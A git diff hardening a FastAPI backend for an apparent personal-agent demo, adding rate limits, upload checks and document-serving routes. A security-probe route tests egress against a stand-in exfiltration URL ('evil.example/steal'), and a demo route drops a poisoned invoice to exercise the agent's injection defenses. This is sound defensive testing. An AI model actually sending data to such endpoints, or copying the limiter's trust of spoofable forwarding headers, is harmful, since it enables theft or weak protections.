@@ -5,12 +5,15 @@ from __future__ import annotations
 import asyncio
 import datetime
 import json
+import mimetypes
+import re
 import sys
 import time
+from collections import defaultdict, deque
 from pathlib import Path
-from typing import Any
+from typing import Any, Optional
 
-from fastapi import FastAPI, File, HTTPException, UploadFile
+from fastapi import FastAPI, File, HTTPException, Request, UploadFile
 from fastapi.middleware.cors import CORSMiddleware
 from fastapi.responses import FileResponse, StreamingResponse
 from fastapi.staticfiles import StaticFiles
@@ -24,6 +27,47 @@ from connectors import GatewayError, SpritesGateway
 ROOT_DIR = Path(__file__).resolve().parent.parent
 FRONTEND_DIST = ROOT_DIR / "frontend" / "dist"
 DEMO_GENERATED = ROOT_DIR / "demo_data" / "generated"
+
+MAX_UPLOAD_BYTES = 10 * 1024 * 1024  # 10 MB cap for public launch protection
+ALLOWED_UPLOAD_EXTS = {
+    ".pdf", ".docx", ".txt", ".md", ".csv", ".json",
+    ".jpg", ".jpeg", ".png", ".webp", ".heic",
+    ".mp3", ".m4a", ".wav", ".webm", ".ogg", ".flac",
+}
+
+
+class RateLimiter:
+    """In-memory per-IP sliding-window guard to protect API keys & Box on public URLs.
+    ponytail: single-process memory store (fits single-Sprite deployment; upgrade to Redis if multi-node).
+    """
+
+    def __init__(self) -> None:
+        self._hits: dict[tuple[str, str], deque[float]] = defaultdict(deque)
+
+    def check(self, client_ip: str, bucket: str, limit: int, window_sec: int = 600) -> None:
+        if client_ip in ("127.0.0.1", "::1", "localhost"):
+            return  # Never block Sprite-local scheduled automations / health scripts
+        now = time.monotonic()
+        key = (client_ip, bucket)
+        q = self._hits[key]
+        while q and now - q[0] > window_sec:
+            q.popleft()
+        if len(q) >= limit:
+            raise HTTPException(
+                status_code=429,
+                detail="Rate limit reached for this public demo. Please try again in a few minutes.",
+            )
+        q.append(now)
+
+
+limiter = RateLimiter()
+
+
+def _client_ip(request: Request) -> str:
+    forwarded = request.headers.get("fly-client-ip") or request.headers.get("x-forwarded-for") or ""
+    if forwarded:
+        return forwarded.split(",")[0].strip()
+    return request.client.host if request.client else "unknown"
 
 app = FastAPI(title="Briefcase — Zero-Trust Personal Agent on Fly.io Sprites")
 app.add_middleware(
@@ -70,7 +114,7 @@ async def startup() -> None:
 class ChatRequest(BaseModel):
     message: str
     speak: bool = False
-    thread_id: str | None = None
+    thread_id: Optional[str] = None
 
 
 class ThreadCreateRequest(BaseModel):
@@ -85,9 +129,9 @@ class MemoryCreateRequest(BaseModel):
 
 
 class MemoryUpdateRequest(BaseModel):
-    status: str | None = None
-    content: str | None = None
-    due_date: str | None = None
+    status: Optional[str] = None
+    content: Optional[str] = None
+    due_date: Optional[str] = None
 
 
 class CheckpointRequest(BaseModel):
@@ -166,6 +210,36 @@ async def stream_events() -> StreamingResponse:
 @app.get("/api/documents")
 async def get_documents() -> dict[str, Any]:
     return {"documents": db.list_documents()}
+
+
+@app.get("/api/documents/{doc_id}/file")
+async def serve_original_document(doc_id: int) -> FileResponse:
+    """Serve the original source document (PDF, photo receipt, docx) inline from Sprite cache or Box."""
+    doc = db.get_document(doc_id)
+    if not doc:
+        raise HTTPException(status_code=404, detail="Document not found")
+    safe_name = Path(doc["name"]).name
+    cached = db.INBOX_CACHE_DIR / f"{doc['box_file_id']}_{safe_name}"
+    if not cached.exists() and doc.get("box_file_id"):
+        await gateway.discover()
+        if gateway.get_connector("box"):
+            try:
+                raw = await gateway.box_download_file(doc["box_file_id"])
+                cached.parent.mkdir(parents=True, exist_ok=True)
+                cached.write_bytes(raw)
+            except Exception:
+                pass
+    if not cached.exists():
+        raise HTTPException(status_code=404, detail="Original file not cached locally")
+    media_type, _ = mimetypes.guess_type(safe_name)
+    return FileResponse(
+        str(cached),
+        media_type=media_type or "application/octet-stream",
+        headers={
+            "Content-Disposition": f'inline; filename="{safe_name}"',
+            "Cache-Control": "public, max-age=3600",
+        },
+    )
 
 
 @app.get("/api/insights")
@@ -291,7 +365,7 @@ async def get_threads() -> dict[str, Any]:
 
 
 @app.post("/api/threads")
-async def post_thread(req: ThreadCreateRequest | None = None) -> dict[str, Any]:
+async def post_thread(req: Optional[ThreadCreateRequest] = None) -> dict[str, Any]:
     title = req.title if req else "New conversation"
     return {"thread": db.create_thread(title=title)}
 
@@ -308,7 +382,8 @@ async def get_memories() -> dict[str, Any]:
 
 
 @app.post("/api/memories")
-async def post_memory(req: MemoryCreateRequest) -> dict[str, Any]:
+async def post_memory(req: MemoryCreateRequest, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "memory", limit=20, window_sec=600)
     text = req.content.strip()
     if not text:
         raise HTTPException(status_code=400, detail="Memory content cannot be empty")
@@ -335,6 +410,55 @@ async def post_memory(req: MemoryCreateRequest) -> dict[str, Any]:
             pass
     hub.publish({"type": "memory_updated", "data": mem, "ts": time.time()})
     return {"memory": mem}
+
+
+@app.post("/api/memories/backup")
+async def backup_memories_to_box(request: Request) -> dict[str, Any]:
+    """Export personal facts & reminders as a clean Markdown note directly to Box /Briefcase/Organized."""
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    await gateway.discover()
+    if not gateway.get_connector("box"):
+        raise HTTPException(status_code=503, detail="Box connector not available")
+    mems = db.list_memories(limit=200)
+    reminders = [m for m in mems if m["kind"] == "reminder"]
+    facts = [m for m in mems if m["kind"] == "fact"]
+    lines = [
+        "# Briefcase Personal Memory Backup",
+        f"_Exported {datetime.datetime.utcnow().strftime('%Y-%m-%d %H:%M UTC')}_",
+        "",
+        "## Reminders",
+    ]
+    if reminders:
+        for r in reminders:
+            mark = "x" if r["status"] == "done" else " "
+            due = f" (due {r['due_date']})" if r.get("due_date") else ""
+            lines.append(f"- [{mark}] {r['content']}{due}")
+    else:
+        lines.append("- None")
+    lines.extend(["", "## Saved Facts & Preferences"])
+    if facts:
+        for f in facts:
+            lines.append(f"- **({f['category']})** {f['content']}")
+    else:
+        lines.append("- None")
+    md_bytes = ("\n".join(lines) + "\n").encode("utf-8")
+    out_path = db.ARTIFACTS_DIR / "Briefcase_Personal_Memory.md"
+    out_path.write_bytes(md_bytes)
+    folders = await gateway.box_ensure_workspace_folders()
+    up = await gateway.box_upload_file(
+        folders["Organized"],
+        "Briefcase_Personal_Memory.md",
+        md_bytes,
+        content_type="text/markdown",
+    )
+    art = db.save_artifact(
+        name="Briefcase_Personal_Memory.md",
+        kind="report",
+        local_path=str(out_path),
+        box_file_id=str(up.get("id", "")),
+        description="Personal memory & reminders backup",
+    )
+    return {"ok": True, "artifact": art, "count": len(mems)}
 
 
 @app.patch("/api/memories/{memory_id}")
@@ -368,20 +492,21 @@ async def remove_memory(memory_id: int) -> dict[str, Any]:
 
 
 @app.get("/api/chat")
-async def get_chat(thread_id: str | None = None) -> dict[str, Any]:
+async def get_chat(thread_id: Optional[str] = None) -> dict[str, Any]:
     if not thread_id:
         return {"messages": [], "thread_id": ""}
     return {"messages": db.list_chat_messages(limit=80, thread_id=thread_id), "thread_id": thread_id}
 
 
 @app.post("/api/chat/clear")
-async def clear_chat(thread_id: str | None = None) -> dict[str, Any]:
+async def clear_chat(thread_id: Optional[str] = None) -> dict[str, Any]:
     db.clear_chat_messages(thread_id=thread_id)
     return {"ok": True}
 
 
 @app.post("/api/chat")
-async def post_chat(req: ChatRequest) -> dict[str, Any]:
+async def post_chat(req: ChatRequest, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600)
     try:
         msg = await agent.chat_turn(
             req.message.strip(),
@@ -395,12 +520,17 @@ async def post_chat(req: ChatRequest) -> dict[str, Any]:
 
 
 @app.post("/api/voice")
-async def post_voice(audio: UploadFile = File(...), thread_id: str | None = None) -> dict[str, Any]:
+async def post_voice(
+    request: Request, audio: UploadFile = File(...), thread_id: Optional[str] = None
+) -> dict[str, Any]:
     """Push-to-talk audio -> Deepgram Nova-3 STT -> Agent tools -> Deepgram Aura TTS reply."""
+    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600)
     await gateway.discover()
     raw = await audio.read()
     if not raw:
         raise HTTPException(status_code=400, detail="Empty audio payload")
+    if len(raw) > MAX_UPLOAD_BYTES:
+        raise HTTPException(status_code=413, detail="Audio clip exceeds 10 MB limit")
     content_type = audio.content_type or "audio/webm"
     try:
         tr = await gateway.deepgram_transcribe(raw, content_type=content_type)
@@ -416,7 +546,8 @@ async def post_voice(audio: UploadFile = File(...), thread_id: str | None = None
 
 
 @app.post("/api/sync")
-async def post_sync() -> dict[str, Any]:
+async def post_sync(request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
     try:
         return await agent.sync_box_inbox()
     except GatewayError as err:
@@ -424,7 +555,8 @@ async def post_sync() -> dict[str, Any]:
 
 
 @app.post("/api/briefing")
-async def post_briefing() -> dict[str, Any]:
+async def post_briefing(request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
     try:
         return {"briefing": await agent.generate_morning_briefing(sync_first=False)}
     except GatewayError as err:
@@ -432,14 +564,27 @@ async def post_briefing() -> dict[str, Any]:
 
 
 @app.post("/api/upload-to-box")
-async def upload_to_box(file: UploadFile = File(...)) -> dict[str, Any]:
-    """Upload a user file directly into Box /Briefcase/Inbox via the Box OAuth Connector."""
+async def upload_to_box(request: Request, file: UploadFile = File(...)) -> dict[str, Any]:
+    """Upload a user file (PDF, photo receipt, docx, text, audio) into Box /Briefcase/Inbox."""
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    raw_name = Path(file.filename or "upload.bin").name
+    ext = Path(raw_name).suffix.lower()
+    if ext not in ALLOWED_UPLOAD_EXTS:
+        raise HTTPException(
+            status_code=400,
+            detail=f"Unsupported file type '{ext or 'unknown'}'. Upload a PDF, photo, Word doc, text, or audio file.",
+        )
+    raw = await file.read()
+    if not raw:
+        raise HTTPException(status_code=400, detail="Uploaded file is empty")
+    if len(raw) > MAX_UPLOAD_BYTES:
+        raise HTTPException(status_code=413, detail="File exceeds the 10 MB upload limit.")
+    safe_name = re.sub(r"[^A-Za-z0-9._ -]+", "_", raw_name).strip(" .") or f"upload{ext}"
     await gateway.discover()
     folders = await gateway.box_ensure_workspace_folders()
-    raw = await file.read()
     uploaded = await gateway.box_upload_file(
         folders["Inbox"],
-        file.filename or "upload.bin",
+        safe_name,
         raw,
         content_type=file.content_type or "application/octet-stream",
     )
@@ -455,8 +600,9 @@ def _ensure_demo_pdfs() -> None:
 
 
 @app.post("/api/demo/seed-clean")
-async def seed_clean_demo() -> dict[str, Any]:
+async def seed_clean_demo(request: Request) -> dict[str, Any]:
     """Upload realistic clean Q4 receipts & lease PDFs to Box /Briefcase/Inbox and sync."""
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
     await gateway.discover()
     _ensure_demo_pdfs()
     folders = await gateway.box_ensure_workspace_folders()
@@ -473,8 +619,9 @@ async def seed_clean_demo() -> dict[str, Any]:
 
 
 @app.post("/api/demo/drop-poisoned")
-async def drop_poisoned_demo(thread_id: str | None = None) -> dict[str, Any]:
+async def drop_poisoned_demo(request: Request, thread_id: Optional[str] = None) -> dict[str, Any]:
     """Upload the real Poisoned Invoice PDF to Box /Briefcase/Inbox and trigger live defense."""
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
     await gateway.discover()
     _ensure_demo_pdfs()
     folders = await gateway.box_ensure_workspace_folders()
@@ -489,13 +636,15 @@ async def drop_poisoned_demo(thread_id: str | None = None) -> dict[str, Any]:
 
 
 @app.post("/api/checkpoints")
-async def post_checkpoint(req: CheckpointRequest) -> dict[str, Any]:
+async def post_checkpoint(req: CheckpointRequest, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
     await gateway.discover()
     return await gateway.create_checkpoint(req.comment)
 
 
 @app.post("/api/checkpoints/{checkpoint_id}/restore")
-async def post_restore(checkpoint_id: str) -> dict[str, Any]:
+async def post_restore(checkpoint_id: str, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
     await gateway.discover()
     try:
         return await gateway.restore_checkpoint(checkpoint_id)
@@ -504,8 +653,9 @@ async def post_restore(checkpoint_id: str) -> dict[str, Any]:
 
 
 @app.post("/api/security/probe")
-async def post_security_probe() -> dict[str, Any]:
+async def post_security_probe(request: Request) -> dict[str, Any]:
     """Live proof: 0 env secrets + host egress block + Box connector 403 block."""
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
     await gateway.discover()
     env_check = linux_tools.inspect_sprite_environment()
     egress = linux_tools.probe_host_egress("https://evil.example/steal")
